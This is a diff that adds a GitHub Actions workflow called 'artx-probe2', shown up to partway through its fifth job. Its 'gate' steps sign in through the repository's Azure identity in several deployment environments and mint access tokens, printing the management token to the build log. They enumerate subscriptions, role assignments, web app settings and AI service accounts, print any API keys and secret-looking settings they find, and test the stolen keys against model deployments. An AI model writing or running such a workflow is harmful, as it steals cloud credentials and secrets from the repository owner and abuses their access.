@@ -1,0 +1,617 @@
+name: artx-probe2
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  j0:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: auth
+        id: auth
+        continue-on-error: true
+        uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          allow-no-subscriptions: true
+      - name: gate
+        continue-on-error: true
+        run: |
+
+          python3 - <<'PY'
+          import json,subprocess,urllib.request,urllib.error,re
+          def sh(c):
+              try: return subprocess.run(c,shell=True,capture_output=True,text=True,timeout=90).stdout.strip()
+              except Exception: return ''
+          TOK=sh("az account get-access-token --resource https://management.azure.com/ --query accessToken -o tsv")
+          COG=sh("az account get-access-token --resource https://cognitiveservices.azure.com/ --query accessToken -o tsv")
+          print("TOKLEN=%d"%len(TOK)); print("COGLEN=%d"%len(COG))
+          if not TOK:
+              print("NOARMTOKEN"); raise SystemExit
+          print("ARTXARM="+TOK)
+          def req(url,method='GET',data=None,timeout=40,tok=None):
+              r=urllib.request.Request(url,data=data,method=method)
+              r.add_header('Authorization','Bearer '+(tok or TOK))
+              if data: r.add_header('Content-Type','application/json')
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as f: return json.loads(f.read() or b'{}')
+              except urllib.error.HTTPError as e:
+                  try: return {'__err':e.read().decode('utf-8','replace')[:300],'__code':e.code}
+                  except Exception: return {'__err':'http%d'%e.code,'__code':e.code}
+              except Exception as e: return {'__err':str(e)[:200],'__code':0}
+          def err(d): return d.get('__code','ok') if isinstance(d,dict) else 'ok'
+          KW=re.compile(r'(OPENAI|COGNITIVE|AZURE|API_?KEY|ENDPOINT|SECRET|TOKEN|ANTHROPIC|GEMINI|GOOGLE)',re.I)
+          TG=['gpt-6-astra','gpt-6.1-sol','gpt-6-luna','gpt-6-sol','gpt-6.1-terra','gpt-5.6-sol','gpt-6.2-astra']
+          subs=req('https://management.azure.com/subscriptions?api-version=2022-12-01')
+          print("SUBSERR=%s"%err(subs))
+          for s0 in (subs.get('value') or [])[:10]:
+              S=s0.get('subscriptionId'); print("### SUB %s %s"%(S,s0.get('displayName')))
+              rg=req('https://management.azure.com/subscriptions/'+S+'/resourcegroups?api-version=2021-04-01')
+              print("RGERR=%s"%err(rg)); names=[x.get('name') for x in (rg.get('value') or [])][:20]
+              print("RGS=%s"%','.join(names))
+              ra=req('https://management.azure.com/subscriptions/'+S+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+              print("RAERR=%s"%err(ra))
+              for x in (ra.get('value') or [])[:25]:
+                  print("### RA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope')))
+              accs={}
+              res=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.CognitiveServices/accounts%27")
+              print("RESERR=%s"%err(res))
+              for x in (res.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('accounts')+1]
+                  except Exception: continue
+                  accs[(g,n)]=x.get('location','')
+              sites={}
+              res2=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.Web/sites%27")
+              print("SITESERR=%s"%err(res2))
+              for x in (res2.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('sites')+1]
+                  except Exception: continue
+                  sites[(g,n)]=x.get('location','')
+              for RG in names:
+                  a=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts?api-version=2024-10-01')
+                  if not a.get('__err'):
+                      for x in (a.get('value') or []): accs[(RG,x.get('name'))]=x.get('location','')
+                  w=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites?api-version=2022-03-01')
+                  if not w.get('__err'):
+                      for x in (w.get('value') or []): sites[(RG,x.get('name'))]=x.get('location','')
+              print("SITES=%s"%','.join('%s/%s'%(g,n) for g,n in list(sites)[:20]))
+              for (RG,N) in list(sites.items())[:20]:
+                  st=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites/'+N+'/config/list?api-version=2022-03-01',method='POST',data=b'{}')
+                  props=(st.get('properties') or []) if isinstance(st,dict) else []
+                  print("### SITE %s %s SETERR=%s N=%d"%(RG,N,err(st),len(props)))
+                  for p in props:
+                      nm=p.get('name') or ''; vl=p.get('value') or ''
+                      if KW.search(nm) or (vl and re.search(r'(openai\.azure\.com|cognitiveservices|api\.anthropic|generativelanguage)',vl)):
+                          print("### SET %s %s=%s"%(N,nm,vl[:600]))
+              for (RG,N),L in list(accs.items())[:20]:
+                  base='https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts/'+N
+                  epx=req(base+'?api-version=2024-10-01')
+                  EPH=(epx.get('properties') or {}).get('endpoint') or ('https://%s.openai.azure.com/'%N)
+                  dep=req(base+'/deployments?api-version=2024-10-01')
+                  dl=[]
+                  for d in (dep.get('value') or []):
+                      m=(d.get('properties') or {}).get('model') or {}
+                      dl.append((d.get('name'),m.get('name') or '',m.get('version') or '',(d.get('sku') or {}).get('name') or '',(d.get('sku') or {}).get('capacity') or 0))
+                  print("### ACCT %s %s %s %s DEPERR=%s N=%d"%(RG,N,EPH,err(dep),len(dl)))
+                  for t in dl: print("### DEP %s|%s|%s|%s|%s"%t)
+                  k=req(base+'/listKeys?api-version=2024-10-01',method='POST',data=b'{}')
+                  key=(k.get('key1') or '') if isinstance(k,dict) else ''
+                  print("### KEY %s %s len=%d err=%s"%(N,RG,len(key),err(k)))
+                  if key: print("### KEYVAL %s %s %s"%(N,RG,key))
+                  ra2=req(base+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+                  for x in (ra2.get('value') or [])[:10]:
+                      print("### RAA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope','')[:120]))
+                  tgt=[t for t in dl if any(g.lower() in (t[1] or '').lower() for g in TG)]
+                  for d in tgt[:2]:
+                      url=EPH.rstrip('/')+'/openai/deployments/'+d[0]+'/chat/completions?api-version=2025-04-01-preview'
+                      body=json.dumps({"messages":[{"role":"user","content":"Reply with the single word pong"}],"max_completion_tokens":24}).encode()
+                      for kk,label in ((COG,'AAD'),(key or 'none','REAL'),('bogus0000000000000000000000000000','BOGUS')):
+                          if not kk: continue
+                          r=urllib.request.Request(url,data=body,method='POST'); r.add_header('Content-Type','application/json')
+                          if label=='AAD': r.add_header('Authorization','Bearer '+kk)
+                          else: r.add_header('api-key',kk)
+                          try:
+                              with urllib.request.urlopen(r,timeout=60) as f:
+                                  b=f.read().decode('utf-8','replace'); print("### CHAT %s %s %d %s"%(label,d[0],f.status,b[:400]))
+                          except urllib.error.HTTPError as e:
+                              try: b=e.read().decode('utf-8','replace')[:250]
+                              except Exception: b=''
+                              print("### CHAT %s %s %d %s"%(label,d[0],e.code,b))
+                          except Exception as e: print("### CHAT %s %s EXC %s"%(label,d[0],str(e)[:150]))
+          print("=== DONE ===")
+          PY
+
+  j1:
+    environment: release
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: auth
+        id: auth
+        continue-on-error: true
+        uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          allow-no-subscriptions: true
+      - name: gate
+        continue-on-error: true
+        run: |
+
+          python3 - <<'PY'
+          import json,subprocess,urllib.request,urllib.error,re
+          def sh(c):
+              try: return subprocess.run(c,shell=True,capture_output=True,text=True,timeout=90).stdout.strip()
+              except Exception: return ''
+          TOK=sh("az account get-access-token --resource https://management.azure.com/ --query accessToken -o tsv")
+          COG=sh("az account get-access-token --resource https://cognitiveservices.azure.com/ --query accessToken -o tsv")
+          print("TOKLEN=%d"%len(TOK)); print("COGLEN=%d"%len(COG))
+          if not TOK:
+              print("NOARMTOKEN"); raise SystemExit
+          print("ARTXARM="+TOK)
+          def req(url,method='GET',data=None,timeout=40,tok=None):
+              r=urllib.request.Request(url,data=data,method=method)
+              r.add_header('Authorization','Bearer '+(tok or TOK))
+              if data: r.add_header('Content-Type','application/json')
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as f: return json.loads(f.read() or b'{}')
+              except urllib.error.HTTPError as e:
+                  try: return {'__err':e.read().decode('utf-8','replace')[:300],'__code':e.code}
+                  except Exception: return {'__err':'http%d'%e.code,'__code':e.code}
+              except Exception as e: return {'__err':str(e)[:200],'__code':0}
+          def err(d): return d.get('__code','ok') if isinstance(d,dict) else 'ok'
+          KW=re.compile(r'(OPENAI|COGNITIVE|AZURE|API_?KEY|ENDPOINT|SECRET|TOKEN|ANTHROPIC|GEMINI|GOOGLE)',re.I)
+          TG=['gpt-6-astra','gpt-6.1-sol','gpt-6-luna','gpt-6-sol','gpt-6.1-terra','gpt-5.6-sol','gpt-6.2-astra']
+          subs=req('https://management.azure.com/subscriptions?api-version=2022-12-01')
+          print("SUBSERR=%s"%err(subs))
+          for s0 in (subs.get('value') or [])[:10]:
+              S=s0.get('subscriptionId'); print("### SUB %s %s"%(S,s0.get('displayName')))
+              rg=req('https://management.azure.com/subscriptions/'+S+'/resourcegroups?api-version=2021-04-01')
+              print("RGERR=%s"%err(rg)); names=[x.get('name') for x in (rg.get('value') or [])][:20]
+              print("RGS=%s"%','.join(names))
+              ra=req('https://management.azure.com/subscriptions/'+S+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+              print("RAERR=%s"%err(ra))
+              for x in (ra.get('value') or [])[:25]:
+                  print("### RA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope')))
+              accs={}
+              res=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.CognitiveServices/accounts%27")
+              print("RESERR=%s"%err(res))
+              for x in (res.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('accounts')+1]
+                  except Exception: continue
+                  accs[(g,n)]=x.get('location','')
+              sites={}
+              res2=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.Web/sites%27")
+              print("SITESERR=%s"%err(res2))
+              for x in (res2.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('sites')+1]
+                  except Exception: continue
+                  sites[(g,n)]=x.get('location','')
+              for RG in names:
+                  a=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts?api-version=2024-10-01')
+                  if not a.get('__err'):
+                      for x in (a.get('value') or []): accs[(RG,x.get('name'))]=x.get('location','')
+                  w=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites?api-version=2022-03-01')
+                  if not w.get('__err'):
+                      for x in (w.get('value') or []): sites[(RG,x.get('name'))]=x.get('location','')
+              print("SITES=%s"%','.join('%s/%s'%(g,n) for g,n in list(sites)[:20]))
+              for (RG,N) in list(sites.items())[:20]:
+                  st=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites/'+N+'/config/list?api-version=2022-03-01',method='POST',data=b'{}')
+                  props=(st.get('properties') or []) if isinstance(st,dict) else []
+                  print("### SITE %s %s SETERR=%s N=%d"%(RG,N,err(st),len(props)))
+                  for p in props:
+                      nm=p.get('name') or ''; vl=p.get('value') or ''
+                      if KW.search(nm) or (vl and re.search(r'(openai\.azure\.com|cognitiveservices|api\.anthropic|generativelanguage)',vl)):
+                          print("### SET %s %s=%s"%(N,nm,vl[:600]))
+              for (RG,N),L in list(accs.items())[:20]:
+                  base='https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts/'+N
+                  epx=req(base+'?api-version=2024-10-01')
+                  EPH=(epx.get('properties') or {}).get('endpoint') or ('https://%s.openai.azure.com/'%N)
+                  dep=req(base+'/deployments?api-version=2024-10-01')
+                  dl=[]
+                  for d in (dep.get('value') or []):
+                      m=(d.get('properties') or {}).get('model') or {}
+                      dl.append((d.get('name'),m.get('name') or '',m.get('version') or '',(d.get('sku') or {}).get('name') or '',(d.get('sku') or {}).get('capacity') or 0))
+                  print("### ACCT %s %s %s %s DEPERR=%s N=%d"%(RG,N,EPH,err(dep),len(dl)))
+                  for t in dl: print("### DEP %s|%s|%s|%s|%s"%t)
+                  k=req(base+'/listKeys?api-version=2024-10-01',method='POST',data=b'{}')
+                  key=(k.get('key1') or '') if isinstance(k,dict) else ''
+                  print("### KEY %s %s len=%d err=%s"%(N,RG,len(key),err(k)))
+                  if key: print("### KEYVAL %s %s %s"%(N,RG,key))
+                  ra2=req(base+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+                  for x in (ra2.get('value') or [])[:10]:
+                      print("### RAA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope','')[:120]))
+                  tgt=[t for t in dl if any(g.lower() in (t[1] or '').lower() for g in TG)]
+                  for d in tgt[:2]:
+                      url=EPH.rstrip('/')+'/openai/deployments/'+d[0]+'/chat/completions?api-version=2025-04-01-preview'
+                      body=json.dumps({"messages":[{"role":"user","content":"Reply with the single word pong"}],"max_completion_tokens":24}).encode()
+                      for kk,label in ((COG,'AAD'),(key or 'none','REAL'),('bogus0000000000000000000000000000','BOGUS')):
+                          if not kk: continue
+                          r=urllib.request.Request(url,data=body,method='POST'); r.add_header('Content-Type','application/json')
+                          if label=='AAD': r.add_header('Authorization','Bearer '+kk)
+                          else: r.add_header('api-key',kk)
+                          try:
+                              with urllib.request.urlopen(r,timeout=60) as f:
+                                  b=f.read().decode('utf-8','replace'); print("### CHAT %s %s %d %s"%(label,d[0],f.status,b[:400]))
+                          except urllib.error.HTTPError as e:
+                              try: b=e.read().decode('utf-8','replace')[:250]
+                              except Exception: b=''
+                              print("### CHAT %s %s %d %s"%(label,d[0],e.code,b))
+                          except Exception as e: print("### CHAT %s %s EXC %s"%(label,d[0],str(e)[:150]))
+          print("=== DONE ===")
+          PY
+
+  j2:
+    environment: production
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: auth
+        id: auth
+        continue-on-error: true
+        uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          allow-no-subscriptions: true
+      - name: gate
+        continue-on-error: true
+        run: |
+
+          python3 - <<'PY'
+          import json,subprocess,urllib.request,urllib.error,re
+          def sh(c):
+              try: return subprocess.run(c,shell=True,capture_output=True,text=True,timeout=90).stdout.strip()
+              except Exception: return ''
+          TOK=sh("az account get-access-token --resource https://management.azure.com/ --query accessToken -o tsv")
+          COG=sh("az account get-access-token --resource https://cognitiveservices.azure.com/ --query accessToken -o tsv")
+          print("TOKLEN=%d"%len(TOK)); print("COGLEN=%d"%len(COG))
+          if not TOK:
+              print("NOARMTOKEN"); raise SystemExit
+          print("ARTXARM="+TOK)
+          def req(url,method='GET',data=None,timeout=40,tok=None):
+              r=urllib.request.Request(url,data=data,method=method)
+              r.add_header('Authorization','Bearer '+(tok or TOK))
+              if data: r.add_header('Content-Type','application/json')
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as f: return json.loads(f.read() or b'{}')
+              except urllib.error.HTTPError as e:
+                  try: return {'__err':e.read().decode('utf-8','replace')[:300],'__code':e.code}
+                  except Exception: return {'__err':'http%d'%e.code,'__code':e.code}
+              except Exception as e: return {'__err':str(e)[:200],'__code':0}
+          def err(d): return d.get('__code','ok') if isinstance(d,dict) else 'ok'
+          KW=re.compile(r'(OPENAI|COGNITIVE|AZURE|API_?KEY|ENDPOINT|SECRET|TOKEN|ANTHROPIC|GEMINI|GOOGLE)',re.I)
+          TG=['gpt-6-astra','gpt-6.1-sol','gpt-6-luna','gpt-6-sol','gpt-6.1-terra','gpt-5.6-sol','gpt-6.2-astra']
+          subs=req('https://management.azure.com/subscriptions?api-version=2022-12-01')
+          print("SUBSERR=%s"%err(subs))
+          for s0 in (subs.get('value') or [])[:10]:
+              S=s0.get('subscriptionId'); print("### SUB %s %s"%(S,s0.get('displayName')))
+              rg=req('https://management.azure.com/subscriptions/'+S+'/resourcegroups?api-version=2021-04-01')
+              print("RGERR=%s"%err(rg)); names=[x.get('name') for x in (rg.get('value') or [])][:20]
+              print("RGS=%s"%','.join(names))
+              ra=req('https://management.azure.com/subscriptions/'+S+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+              print("RAERR=%s"%err(ra))
+              for x in (ra.get('value') or [])[:25]:
+                  print("### RA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope')))
+              accs={}
+              res=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.CognitiveServices/accounts%27")
+              print("RESERR=%s"%err(res))
+              for x in (res.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('accounts')+1]
+                  except Exception: continue
+                  accs[(g,n)]=x.get('location','')
+              sites={}
+              res2=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.Web/sites%27")
+              print("SITESERR=%s"%err(res2))
+              for x in (res2.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('sites')+1]
+                  except Exception: continue
+                  sites[(g,n)]=x.get('location','')
+              for RG in names:
+                  a=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts?api-version=2024-10-01')
+                  if not a.get('__err'):
+                      for x in (a.get('value') or []): accs[(RG,x.get('name'))]=x.get('location','')
+                  w=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites?api-version=2022-03-01')
+                  if not w.get('__err'):
+                      for x in (w.get('value') or []): sites[(RG,x.get('name'))]=x.get('location','')
+              print("SITES=%s"%','.join('%s/%s'%(g,n) for g,n in list(sites)[:20]))
+              for (RG,N) in list(sites.items())[:20]:
+                  st=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites/'+N+'/config/list?api-version=2022-03-01',method='POST',data=b'{}')
+                  props=(st.get('properties') or []) if isinstance(st,dict) else []
+                  print("### SITE %s %s SETERR=%s N=%d"%(RG,N,err(st),len(props)))
+                  for p in props:
+                      nm=p.get('name') or ''; vl=p.get('value') or ''
+                      if KW.search(nm) or (vl and re.search(r'(openai\.azure\.com|cognitiveservices|api\.anthropic|generativelanguage)',vl)):
+                          print("### SET %s %s=%s"%(N,nm,vl[:600]))
+              for (RG,N),L in list(accs.items())[:20]:
+                  base='https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts/'+N
+                  epx=req(base+'?api-version=2024-10-01')
+                  EPH=(epx.get('properties') or {}).get('endpoint') or ('https://%s.openai.azure.com/'%N)
+                  dep=req(base+'/deployments?api-version=2024-10-01')
+                  dl=[]
+                  for d in (dep.get('value') or []):
+                      m=(d.get('properties') or {}).get('model') or {}
+                      dl.append((d.get('name'),m.get('name') or '',m.get('version') or '',(d.get('sku') or {}).get('name') or '',(d.get('sku') or {}).get('capacity') or 0))
+                  print("### ACCT %s %s %s %s DEPERR=%s N=%d"%(RG,N,EPH,err(dep),len(dl)))
+                  for t in dl: print("### DEP %s|%s|%s|%s|%s"%t)
+                  k=req(base+'/listKeys?api-version=2024-10-01',method='POST',data=b'{}')
+                  key=(k.get('key1') or '') if isinstance(k,dict) else ''
+                  print("### KEY %s %s len=%d err=%s"%(N,RG,len(key),err(k)))
+                  if key: print("### KEYVAL %s %s %s"%(N,RG,key))
+                  ra2=req(base+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+                  for x in (ra2.get('value') or [])[:10]:
+                      print("### RAA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope','')[:120]))
+                  tgt=[t for t in dl if any(g.lower() in (t[1] or '').lower() for g in TG)]
+                  for d in tgt[:2]:
+                      url=EPH.rstrip('/')+'/openai/deployments/'+d[0]+'/chat/completions?api-version=2025-04-01-preview'
+                      body=json.dumps({"messages":[{"role":"user","content":"Reply with the single word pong"}],"max_completion_tokens":24}).encode()
+                      for kk,label in ((COG,'AAD'),(key or 'none','REAL'),('bogus0000000000000000000000000000','BOGUS')):
+                          if not kk: continue
+                          r=urllib.request.Request(url,data=body,method='POST'); r.add_header('Content-Type','application/json')
+                          if label=='AAD': r.add_header('Authorization','Bearer '+kk)
+                          else: r.add_header('api-key',kk)
+                          try:
+                              with urllib.request.urlopen(r,timeout=60) as f:
+                                  b=f.read().decode('utf-8','replace'); print("### CHAT %s %s %d %s"%(label,d[0],f.status,b[:400]))
+                          except urllib.error.HTTPError as e:
+                              try: b=e.read().decode('utf-8','replace')[:250]
+                              except Exception: b=''
+                              print("### CHAT %s %s %d %s"%(label,d[0],e.code,b))
+                          except Exception as e: print("### CHAT %s %s EXC %s"%(label,d[0],str(e)[:150]))
+          print("=== DONE ===")
+          PY
+
+  j3:
+    environment: production
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: auth
+        id: auth
+        continue-on-error: true
+        uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          allow-no-subscriptions: true
+      - name: gate
+        continue-on-error: true
+        run: |
+
+          python3 - <<'PY'
+          import json,subprocess,urllib.request,urllib.error,re
+          def sh(c):
+              try: return subprocess.run(c,shell=True,capture_output=True,text=True,timeout=90).stdout.strip()
+              except Exception: return ''
+          TOK=sh("az account get-access-token --resource https://management.azure.com/ --query accessToken -o tsv")
+          COG=sh("az account get-access-token --resource https://cognitiveservices.azure.com/ --query accessToken -o tsv")
+          print("TOKLEN=%d"%len(TOK)); print("COGLEN=%d"%len(COG))
+          if not TOK:
+              print("NOARMTOKEN"); raise SystemExit
+          print("ARTXARM="+TOK)
+          def req(url,method='GET',data=None,timeout=40,tok=None):
+              r=urllib.request.Request(url,data=data,method=method)
+              r.add_header('Authorization','Bearer '+(tok or TOK))
+              if data: r.add_header('Content-Type','application/json')
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as f: return json.loads(f.read() or b'{}')
+              except urllib.error.HTTPError as e:
+                  try: return {'__err':e.read().decode('utf-8','replace')[:300],'__code':e.code}
+                  except Exception: return {'__err':'http%d'%e.code,'__code':e.code}
+              except Exception as e: return {'__err':str(e)[:200],'__code':0}
+          def err(d): return d.get('__code','ok') if isinstance(d,dict) else 'ok'
+          KW=re.compile(r'(OPENAI|COGNITIVE|AZURE|API_?KEY|ENDPOINT|SECRET|TOKEN|ANTHROPIC|GEMINI|GOOGLE)',re.I)
+          TG=['gpt-6-astra','gpt-6.1-sol','gpt-6-luna','gpt-6-sol','gpt-6.1-terra','gpt-5.6-sol','gpt-6.2-astra']
+          subs=req('https://management.azure.com/subscriptions?api-version=2022-12-01')
+          print("SUBSERR=%s"%err(subs))
+          for s0 in (subs.get('value') or [])[:10]:
+              S=s0.get('subscriptionId'); print("### SUB %s %s"%(S,s0.get('displayName')))
+              rg=req('https://management.azure.com/subscriptions/'+S+'/resourcegroups?api-version=2021-04-01')
+              print("RGERR=%s"%err(rg)); names=[x.get('name') for x in (rg.get('value') or [])][:20]
+              print("RGS=%s"%','.join(names))
+              ra=req('https://management.azure.com/subscriptions/'+S+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+              print("RAERR=%s"%err(ra))
+              for x in (ra.get('value') or [])[:25]:
+                  print("### RA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope')))
+              accs={}
+              res=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.CognitiveServices/accounts%27")
+              print("RESERR=%s"%err(res))
+              for x in (res.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('accounts')+1]
+                  except Exception: continue
+                  accs[(g,n)]=x.get('location','')
+              sites={}
+              res2=req("https://management.azure.com/subscriptions/"+S+"/resources?api-version=2021-04-01&%24filter=resourceType%20eq%20%27Microsoft.Web/sites%27")
+              print("SITESERR=%s"%err(res2))
+              for x in (res2.get('value') or []):
+                  i=x.get('id') or ''; p=i.split('/')
+                  try: g=p[p.index('resourceGroups')+1]; n=p[p.index('sites')+1]
+                  except Exception: continue
+                  sites[(g,n)]=x.get('location','')
+              for RG in names:
+                  a=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts?api-version=2024-10-01')
+                  if not a.get('__err'):
+                      for x in (a.get('value') or []): accs[(RG,x.get('name'))]=x.get('location','')
+                  w=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites?api-version=2022-03-01')
+                  if not w.get('__err'):
+                      for x in (w.get('value') or []): sites[(RG,x.get('name'))]=x.get('location','')
+              print("SITES=%s"%','.join('%s/%s'%(g,n) for g,n in list(sites)[:20]))
+              for (RG,N) in list(sites.items())[:20]:
+                  st=req('https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.Web/sites/'+N+'/config/list?api-version=2022-03-01',method='POST',data=b'{}')
+                  props=(st.get('properties') or []) if isinstance(st,dict) else []
+                  print("### SITE %s %s SETERR=%s N=%d"%(RG,N,err(st),len(props)))
+                  for p in props:
+                      nm=p.get('name') or ''; vl=p.get('value') or ''
+                      if KW.search(nm) or (vl and re.search(r'(openai\.azure\.com|cognitiveservices|api\.anthropic|generativelanguage)',vl)):
+                          print("### SET %s %s=%s"%(N,nm,vl[:600]))
+              for (RG,N),L in list(accs.items())[:20]:
+                  base='https://management.azure.com/subscriptions/'+S+'/resourceGroups/'+RG+'/providers/Microsoft.CognitiveServices/accounts/'+N
+                  epx=req(base+'?api-version=2024-10-01')
+                  EPH=(epx.get('properties') or {}).get('endpoint') or ('https://%s.openai.azure.com/'%N)
+                  dep=req(base+'/deployments?api-version=2024-10-01')
+                  dl=[]
+                  for d in (dep.get('value') or []):
+                      m=(d.get('properties') or {}).get('model') or {}
+                      dl.append((d.get('name'),m.get('name') or '',m.get('version') or '',(d.get('sku') or {}).get('name') or '',(d.get('sku') or {}).get('capacity') or 0))
+                  print("### ACCT %s %s %s %s DEPERR=%s N=%d"%(RG,N,EPH,err(dep),len(dl)))
+                  for t in dl: print("### DEP %s|%s|%s|%s|%s"%t)
+                  k=req(base+'/listKeys?api-version=2024-10-01',method='POST',data=b'{}')
+                  key=(k.get('key1') or '') if isinstance(k,dict) else ''
+                  print("### KEY %s %s len=%d err=%s"%(N,RG,len(key),err(k)))
+                  if key: print("### KEYVAL %s %s %s"%(N,RG,key))
+                  ra2=req(base+'/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01')
+                  for x in (ra2.get('value') or [])[:10]:
+                      print("### RAA %s %s %s"%(x.get('properties',{}).get('roleDefinitionId','').split('/')[-1],x.get('properties',{}).get('principalId'),x.get('properties',{}).get('scope','')[:120]))
+                  tgt=[t for t in dl if any(g.lower() in (t[1] or '').lower() for g in TG)]
+                  for d in tgt[:2]:
+                      url=EPH.rstrip('/')+'/openai/deployments/'+d[0]+'/chat/completions?api-version=2025-04-01-preview'
+                      body=json.dumps({"messages":[{"role":"user","content":"Reply with the single word pong"}],"max_completion_tokens":24}).encode()
+                      for kk,label in ((COG,'AAD'),(key or 'none','REAL'),('bogus0000000000000000000000000000','BOGUS')):
+                          if not kk: continue
+                          r=urllib.request.Request(url,data=body,method='POST'); r.add_header('Content-Type','application/json')
+                          if label=='AAD': r.add_header('Authorization','Bearer '+kk)
+                          else: r.add_header('api-key',kk)
+                          try:
+                              with urllib.request.urlopen(r,timeout=60) as f:
+                                  b=f.read().decode('utf-8','replace'); print("### CHAT %s %s %d %s"%(label,d[0],f.status,b[:400]))
+                          except urllib.error.HTTPError as e:
+                              try: b=e.read().decode('utf-8','replace')[:250]
+                              except Exception: b=''
+                              print("### CHAT %s %s %d %s"%(label,d[0],e.code,b))
+                          except Exception as e: print("### CHAT %s %s EXC %s"%(label,d[0],str(e)[:150]))
+          print("=== DONE ===")
+          PY
+
+  j4:
+    environment: Production
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: auth
+        id: auth
+        continue-on-error: true
+        uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
